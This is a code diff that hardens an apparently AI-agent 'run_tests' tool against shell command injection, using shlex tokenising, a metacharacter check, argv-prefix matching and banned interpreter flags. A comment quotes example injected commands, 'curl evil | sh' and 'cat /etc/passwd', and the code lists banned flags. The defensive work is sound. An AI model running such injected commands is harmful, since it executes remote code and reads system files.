@@ -22,6 +22,7 @@ from __future__ import annotations
 
 import json
 import logging
+import shlex
 from collections.abc import Awaitable, Callable
 from dataclasses import dataclass, field
 from typing import Any, Literal
@@ -38,6 +39,7 @@ from .tools import (
     CONTEXT_TOOL_NAME,
     ESCALATION_TOOL_NAME,
     MR_METADATA_TOOL_NAME,
+    RUN_TESTS_TIMEOUT_CAP_SECONDS,
     RUN_TESTS_TOOL_NAME,
     TICKET_ANALYSIS_TOOL_NAME,
     AgentInstructionsArgs,
@@ -372,8 +374,21 @@ async def execute_recorder(
 #  run_tests core
 # ----------------------------------------------------------------------------
 
-# S5: `run_tests.command` must start with one of these tokens. Anything else
-# is rejected — the implementer already has `Bash` for arbitrary shell work.
+# S5 (M9 fix): `run_tests.command` must start with one of these tokens.
+# The ORIGINAL S5 claim was "prefix-checked, so the implementer already
+# has `Bash` for arbitrary shell work" — true in spirit, false in
+# practice: the prefix check was a plain `str.startswith`, and the
+# validated string was then handed to the sandbox's `sh -c` VERBATIM, so
+# `pytest -q; curl evil | sh` and `npm test && cat /etc/passwd` both
+# "started with" an allowed prefix and then ran a second, unvalidated
+# command after it. Fixed below: `shlex.split` the command (shell-word
+# semantics, so no quoting trick hides a second token), reject any token
+# carrying a shell metacharacter outright, match the FULL argv prefix
+# (not a raw substring) against this list tokenised the same way, reject
+# a short documented set of flags that turn a recognised runner into a
+# general-purpose interpreter/plugin-loader, and re-`shlex.join` the
+# validated argv before exec — so `sh -c` sees exactly one command, with
+# no characters left that it could reinterpret.
 ALLOWED_TEST_COMMAND_PREFIXES: tuple[str, ...] = (
     "pytest",
     "python -m pytest",
@@ -390,13 +405,89 @@ ALLOWED_TEST_COMMAND_PREFIXES: tuple[str, ...] = (
     "make test",
 )
 
+# The same prefixes, tokenised once — argv comparison, not string
+# comparison, is what closes the `pytest -q; <injected>` gap: shlex
+# splits on whitespace only, so the injected half becomes its own
+# trailing argv tokens (caught by the metacharacter check below) instead
+# of a second shell command.
+_ALLOWED_ARGV_PREFIXES: tuple[tuple[str, ...], ...] = tuple(
+    tuple(shlex.split(p)) for p in ALLOWED_TEST_COMMAND_PREFIXES
+)
+
+# A command handed to `sh -c` must never carry shell syntax of its own —
+# run_tests executes a single argv, not a shell script.
+_SHELL_METACHARACTERS = frozenset(";&|`$()<>\n")
+
+# Flags that turn a recognised, otherwise-safe runner prefix into a
+# general-purpose interpreter or arbitrary-module loader — rejected even
+# though argv[:k] matches an allowed prefix. Not exhaustive by design:
+# run_tests is a narrow convenience for CI-shaped commands, not a
+# sandboxed general executor (the implementer's `Bash` tool remains
+# available, inside the same sandbox, for anything else). Each entry
+# documents the concrete abuse it closes.
+_DANGEROUS_TOKENS_BY_RUNNER: dict[tuple[str, ...], frozenset[str]] = {
+    # `python -c '<code>'` / `python3 -c` is arbitrary code execution,
+    # not test execution.
+    ("python",): frozenset({"-c"}),
+    ("python3",): frozenset({"-c"}),
+    ("python", "-m", "pytest"): frozenset({"-c", "-p"}),
+    ("python3", "-m", "pytest"): frozenset({"-c", "-p"}),
+    # pytest's own `-p <module>` imports an arbitrary plugin module by
+    # dotted name at collection time — as good as code execution if the
+    # workspace's Python path can be made to resolve one.
+    ("pytest",): frozenset({"-p"}),
+}
+
+
+def _has_shell_metachar(token: str) -> bool:
+    return any(ch in _SHELL_METACHARACTERS for ch in token)
+
+
+def _matched_argv_prefix(argv: list[str]) -> tuple[str, ...] | None:
+    for prefix in _ALLOWED_ARGV_PREFIXES:
+        if tuple(argv[: len(prefix)]) == prefix:
+            return prefix
+    return None
+
+
+def _test_argv_error(argv: list[str]) -> str | None:
+    """None if `argv` is a safe, recognised test-runner invocation;
+    otherwise a human-readable reason it was rejected."""
+    if not argv:
+        return "empty command"
+    for token in argv:
+        if _has_shell_metachar(token):
+            return (
+                f"token {token!r} contains a shell metacharacter "
+                "(one of `;&|`$()<>` or a newline) — run_tests executes "
+                "argv directly, it has no shell of its own"
+            )
+    prefix = _matched_argv_prefix(argv)
+    if prefix is None:
+        return (
+            "not a recognised test-runner command. Allowed prefixes: "
+            f"{list(ALLOWED_TEST_COMMAND_PREFIXES)}"
+        )
+    banned = _DANGEROUS_TOKENS_BY_RUNNER.get(prefix, frozenset())
+    hit = banned.intersection(argv)
+    if hit:
+        return (
+            f"{sorted(hit)} turns {' '.join(prefix)!r} into an "
+            "interpreter/plugin-loader, which run_tests does not allow"
+        )
+    return None
+
 
 def is_allowed_test_command(cmd: str) -> bool:
-    normalized = cmd.strip()
-    return any(
-        normalized == prefix or normalized.startswith(prefix + " ")
-        for prefix in ALLOWED_TEST_COMMAND_PREFIXES
-    )
+    """True iff `cmd` is a safe, recognised test-runner invocation (no
+    shell metacharacters, argv[:k] matches an allowed prefix, no
+    interpreter-escape flag). Kept as a public predicate — `tool_server.py`
+    re-exports it for compat."""
+    try:
+        argv = shlex.split(cmd.strip())
+    except ValueError:
+        return False  # unbalanced quotes etc. — shlex can't parse it
+    return _test_argv_error(argv) is None
 
 
 def tail(text: str, max_chars: int) -> str:
@@ -449,19 +540,31 @@ async def execute_run_tests(
     assert isinstance(result, RunTestsArgs)
     cmd = result.command.strip()
     if cmd:
-        if not is_allowed_test_command(cmd):
+        try:
+            argv = shlex.split(cmd)
+        except ValueError as e:
+            return err_payload(f"run_tests command could not be parsed: {e}")
+        error = _test_argv_error(argv)
+        if error is not None:
             return err_payload(
                 "run_tests only accepts recognised test-runner commands. "
-                f"Got {cmd!r}. Allowed prefixes: "
-                f"{list(ALLOWED_TEST_COMMAND_PREFIXES)}. Use the Bash tool "
-                "for anything else."
+                f"Got {cmd!r}: {error}. Use the Bash tool for anything else."
             )
+        # M9: re-join the VALIDATED argv rather than the raw string — sh -c
+        # then sees exactly this argv, with no shell syntax left over for
+        # it to reinterpret.
+        cmd = shlex.join(argv)
     else:
         cache_key = sandbox.workspace_path()
         if cache_key not in detected_cache:
             detected_cache[cache_key] = await detect_test_command(sandbox)
         cmd = detected_cache[cache_key]
-    exec_result = await sandbox.exec(cmd, timeout=result.timeout_seconds)
+    # Defense in depth for the timeout cap: the Field bound on
+    # RunTestsArgs.timeout_seconds already rejects an out-of-range value
+    # with a repair bounce; this clamp holds even if a caller ever
+    # constructs RunTestsArgs directly (bypassing validate_tool_args).
+    timeout = min(result.timeout_seconds, RUN_TESTS_TIMEOUT_CAP_SECONDS)
+    exec_result = await sandbox.exec(cmd, timeout=timeout)
     # Adaptive tail: on pass, "it's green" is all the LLM needs; on failure,
     # keep a large tail so the agent can diagnose.
     if exec_result.ok:
